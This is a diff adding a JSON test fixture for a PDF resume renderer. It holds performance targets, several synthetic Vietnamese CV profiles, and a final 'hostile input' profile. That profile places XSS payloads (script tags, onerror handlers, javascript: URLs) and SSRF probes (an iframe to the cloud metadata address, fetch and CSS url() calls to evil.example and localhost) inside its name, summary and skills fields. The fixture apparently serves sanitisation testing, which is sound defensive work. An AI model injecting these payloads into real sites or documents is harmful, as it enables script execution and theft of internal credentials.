@@ -1,0 +1,177 @@
+{
+  "fixtureVersion": "1.0.0",
+  "seed": 20261204,
+  "syntheticOnly": true,
+  "preRunTargets": {
+    "singlePagePdfRenderMsMax": 5000,
+    "multiPagePdfRenderMsMax": 8000,
+    "singlePageSessionLatencyMsMax": 10000,
+    "multiPageSessionLatencyMsMax": 12000,
+    "chromiumRendererRssMbMax": 512,
+    "popplerInspectLatencyMsMax": 2000
+  },
+  "normalVietnameseProfile": {
+    "fullName": "Nguyễn Minh Quân",
+    "headline": "Kỹ sư Phần mềm Backend (Node.js / PostgreSQL)",
+    "email": "quan.nguyen.synthetic@example.test",
+    "phone": "+84 900 000 101",
+    "location": "Thành phố Hồ Chí Minh, Việt Nam",
+    "summary": "Kỹ sư phát triển hệ thống phân tán và cơ sở dữ liệu với hơn 5 năm kinh nghiệm xây dựng dịch vụ API ổn định, an toàn dữ liệu và tối ưu hiệu năng xử lý tiếng Việt chuẩn Unicode.",
+    "skills": [
+      "TypeScript",
+      "Node.js",
+      "PostgreSQL",
+      "Docker",
+      "Kiểm thử tự động"
+    ],
+    "experiences": [
+      {
+        "role": "Kỹ sư Phần mềm Cấp cao",
+        "company": "Công ty Công nghệ Tổng hợp Việt Nam",
+        "period": "03/2023 – Hiện tại",
+        "location": "TP. Hồ Chí Minh",
+        "bullets": [
+          "Thiết kế hàng đợi công việc bền vững trên PostgreSQL xử lý 12.000 tác vụ mỗi ngày không trùng lặp.",
+          "Áp dụng kiểm soát truy cập theo tài khoản và chuẩn hóa dữ liệu đầu vào tiếng Việt có dấu."
+        ]
+      }
+    ],
+    "projects": [
+      {
+        "name": "Hệ thống Tạo Hồ sơ Bền vững",
+        "summary": "Xây dựng bộ kết xuất PDF cô lập mạng và kiểm tra phông chữ tự động.",
+        "highlights": [
+          "Giảm tỷ lệ lỗi ký tự tiếng Việt xuống 0 trên các mẫu chuẩn A4."
+        ]
+      }
+    ],
+    "education": [
+      {
+        "degree": "Cử nhân Khoa học Máy tính",
+        "institution": "Đại học Bách khoa — ĐHQG TP.HCM",
+        "period": "2016 – 2020",
+        "details": "Tốt nghiệp loại Giỏi, chuyên ngành Hệ thống Thông tin."
+      }
+    ],
+    "certifications": [
+      "Chứng chỉ Kiến trúc Đám mây Tổng hợp (2024)"
+    ]
+  },
+  "minimalMissingSectionsProfile": {
+    "fullName": "Trần Thị Bảo Ngọc",
+    "email": "ngoc.tran.synthetic@example.test",
+    "skills": [
+      "Quản lý dự án",
+      "Phân tích nghiệp vụ"
+    ]
+  },
+  "longMultiPageProfile": {
+    "fullName": "Lê Hoàng Phúc",
+    "headline": "Kiến trúc sư Hệ thống & Quản trị Cơ sở dữ liệu",
+    "email": "phuc.le.synthetic@example.test",
+    "phone": "+84 900 000 202",
+    "location": "Hà Nội, Việt Nam",
+    "summary": "Hơn 9 năm kinh nghiệm thiết kế hệ thống tài chính, thương mại điện tử và nền tảng xử lý tài liệu quy mô lớn với yêu cầu nghiêm ngặt về bảo mật, khả năng phục hồi sau sự cố và độ chính xác dữ liệu tiếng Việt.",
+    "skills": [
+      "PostgreSQL",
+      "TypeScript",
+      "NestJS",
+      "Kubernetes",
+      "Terraform",
+      "Redis",
+      "Bảo mật ứng dụng",
+      "Giám sát hệ thống"
+    ],
+    "experiences": [
+      {
+        "role": "Kiến trúc sư Hệ thống Chính",
+        "company": "Tập đoàn Giải pháp Số Đông Dương",
+        "period": "01/2024 – Hiện tại",
+        "location": "Hà Nội",
+        "bullets": [
+          "Dẫn dắt kiến trúc tách biệt vùng dữ liệu nhạy cảm và vùng trình duyệt không kết nối Internet.",
+          "Thiết kế cơ chế đối soát chữ ký số SHA-256 giữa bản xem trước và bản xuất PDF cuối cùng.",
+          "Tối ưu truy vấn PostgreSQL giảm 45% độ trễ p95 dưới tải hỗn hợp.",
+          "Xây dựng quy trình kiểm thử tự động với Testcontainers và kiểm tra lỗi phông chữ tiếng Việt."
+        ]
+      },
+      {
+        "role": "Trưởng nhóm Kỹ thuật Backend",
+        "company": "Công ty Cổ phần Hạ tầng Dữ liệu Miền Bắc",
+        "period": "06/2021 – 12/2023",
+        "location": "Hà Nội",
+        "bullets": [
+          "Triển khai hàng đợi công việc bất đồng bộ với cơ chế khóa thuê có thời hạn và thu hồi quyền.",
+          "Đảm bảo ghi nhật ký kiểm toán bắt buộc và che giấu dữ liệu cá nhân theo chuẩn nội bộ.",
+          "Xây dựng bộ công cụ kiểm tra an toàn SSFR và chặn chuyển hướng tới dải mạng nội bộ.",
+          "Phối hợp nhóm sản phẩm chuẩn hóa biểu mẫu động và xác thực phiên bản phê duyệt."
+        ]
+      },
+      {
+        "role": "Kỹ sư Phần mềm Trung cấp",
+        "company": "Xưởng Phần mềm Đổi mới Sáng tạo",
+        "period": "08/2018 – 05/2021",
+        "location": "Đà Nẵng",
+        "bullets": [
+          "Phát triển dịch vụ quản lý hồ sơ ứng viên và đồng bộ trạng thái ứng tuyển.",
+          "Tối ưu hóa quy trình tạo báo cáo nhiều trang không bị cắt chữ ở ranh giới trang A4.",
+          "Viết bộ kiểm thử tích hợp xác minh khôi phục sau khi tắt tiến trình đột ngột."
+        ]
+      },
+      {
+        "role": "Lập trình viên Phần mềm",
+        "company": "Trung tâm Nghiên cứu Ứng dụng Mở",
+        "period": "07/2016 – 07/2018",
+        "location": "Hà Nội",
+        "bullets": [
+          "Xây dựng các mô-đun xử lý văn bản tiếng Việt chuẩn UTF-8 và xuất tài liệu lưu trữ.",
+          "Tham gia bảo trì hệ thống cơ sở dữ liệu quan hệ và viết tài liệu kỹ thuật."
+        ]
+      }
+    ],
+    "projects": [
+      {
+        "name": "Nền tảng Xuất bản Tài liệu An toàn A4",
+        "summary": "Hệ thống kết xuất tài liệu nhiều trang trong container không quyền root và không mạng ngoài.",
+        "highlights": [
+          "Hỗ trợ đầy đủ dấu thanh tiếng Việt và kiểm chứng bằng Poppler pdffonts/pdftotext.",
+          "Đảm bảo tính toàn vẹn dữ liệu bằng mã băm bất biến theo từng phiên bản."
+        ]
+      },
+      {
+        "name": "Bộ công cụ Kiểm tra BOLA & Cô lập Thuê bao",
+        "summary": "Tự động kiểm tra truy cập chéo tài khoản và thu hồi dữ liệu khi người dùng xóa tài khoản.",
+        "highlights": [
+          "Ngăn chặn rò rỉ tệp nhị phân sau khi thu hồi sự đồng ý hoặc xóa mềm."
+        ]
+      }
+    ],
+    "education": [
+      {
+        "degree": "Thạc sĩ An toàn Thông tin",
+        "institution": "Đại học Bách khoa Hà Nội",
+        "period": "2017 – 2019",
+        "details": "Luận văn về cô lập tiến trình và kiểm soát luồng dữ liệu."
+      },
+      {
+        "degree": "Kỹ sư Công nghệ Thông tin",
+        "institution": "Đại học Công nghệ — ĐHQGHN",
+        "period": "2012 – 2016"
+      }
+    ],
+    "certifications": [
+      "Chứng chỉ Bảo mật Ứng dụng Web Thực hành (2023)",
+      "Chứng chỉ Quản trị PostgreSQL Nâng cao (2022)"
+    ]
+  },
+  "hostileInputProfile": {
+    "fullName": "Phạm Văn An <script>alert(1)</script>",
+    "headline": "Developer <iframe src=\"http://169.254.169.254/latest/meta-data/\"></iframe>",
+    "email": "an.pham.synthetic@example.test",
+    "summary": "javascript:alert('xss') url(http://169.254.169.254/steal) onerror=fetch('http://evil.example')",
+    "skills": [
+      "<img src=x onerror=alert(1)>",
+      "style=\"background:url(http://127.0.0.1:9999/leak)\""
+    ]
+  }
+}
